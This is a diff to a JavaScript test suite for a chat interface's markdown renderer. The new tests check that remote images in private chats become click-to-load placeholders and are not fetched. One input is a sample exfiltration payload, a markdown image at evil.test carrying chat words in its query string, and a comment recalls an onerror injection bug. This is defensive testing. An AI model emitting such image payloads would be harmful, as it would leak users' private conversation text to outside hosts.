@@ -5,7 +5,13 @@
 // 2026-11-13: a link typed inside an image url closed src="…" and left an
 // onerror behind.
 
-const { inlineMarkdown } = await import('../../interfaces/web/static/shared/inline-md.js');
+const { inlineMarkdown, remoteImages } = await import('../../interfaces/web/static/shared/inline-md.js');
+
+// A remote picture is drawn only where the page was told the chat is not
+// private (the end of this file has the other case). Everything the corpus
+// pinned before 2.18 is that case.
+const closedAtStart = inlineMarkdown('![cat](https://x.test/c.png)');
+remoteImages(true);
 
 let failed = 0, passed = 0;
 const ok = (cond, name, detail = '') => {
@@ -50,7 +56,8 @@ function attrNames(html) {
     return names;
 }
 const ALLOWED = new Set(['src', 'alt', 'class', 'referrerpolicy', 'loading',
-                         'href', 'target', 'rel', 'type', 'checked', 'disabled']);
+                         'href', 'target', 'rel', 'type', 'checked', 'disabled',
+                         'role', 'tabindex', 'data-src', 'data-alt', 'title']);
 const clean = (name, text) => {
     const out = md(text);
     const extra = attrNames(out).filter(n => !ALLOWED.has(n));
@@ -115,6 +122,30 @@ nasty.forEach((t, n) => clean(`nasty ${n}`, t));
 for (let a = 0; a < nasty.length; a++) {
     for (let b = 0; b < nasty.length; b++) clean(`nasty ${a}+${b}`, `${nasty[a]} ${nasty[b]}`);
 }
+
+// ── a remote picture where nobody said the chat is not private (2.18) ──
+// Drawn, the browser fetches the address at once: in a private chat that is
+// the chat's words leaving in a query string. It is a line to click instead.
+const PENDING = '<span class="chat-img-pending" role="button" tabindex="0" data-src="https://x.test/c.png" data-alt="cat" '
+    + 'title="https://x.test/c.png">\u{1F5BC} picture from x.test, not loaded. Click to load it.</span>';
+eq('before anybody vouched for the chat: no <img>', closedAtStart, PENDING);
+remoteImages(false);
+eq('a private chat: no <img>', md('![cat](https://x.test/c.png)'), PENDING);
+const leak = md('![x](https://evil.test/p.png?q=what+she+said)');
+ok(!leak.includes('<img') && !leak.includes(' src='), 'nothing in a private chat makes the browser fetch', leak);
+ok(leak.includes('data-src="https://evil.test/p.png?q=what+she+said"') && leak.includes('picture from evil.test'),
+   'the address is kept for the click, and the host is said', leak);
+eq('a link is still a link', md('[site](https://x.test/a)'), '<a href="https://x.test/a" target="_blank" rel="noopener">site</a>');
+for (const notTrue of ['yes', 1, undefined, null, {}]) {
+    remoteImages(notTrue);
+    ok(!md('![cat](https://x.test/c.png)').includes('<img'), `only true opens it (${String(notTrue)})`);
+}
+remoteImages(false);
+nasty.forEach((t, n) => clean(`nasty ${n}, not loaded`, t));
+for (let a = 0; a < nasty.length; a++) {
+    for (let b = 0; b < nasty.length; b++) clean(`nasty ${a}+${b}, not loaded`, `${nasty[a]} ${nasty[b]}`);
+}
+ok(!nasty.map(md).join('').includes('<img'), 'none of them draws a picture');
 
 console.log(`${passed} passed, ${failed} failed`);
 if (failed) process.exit(1);
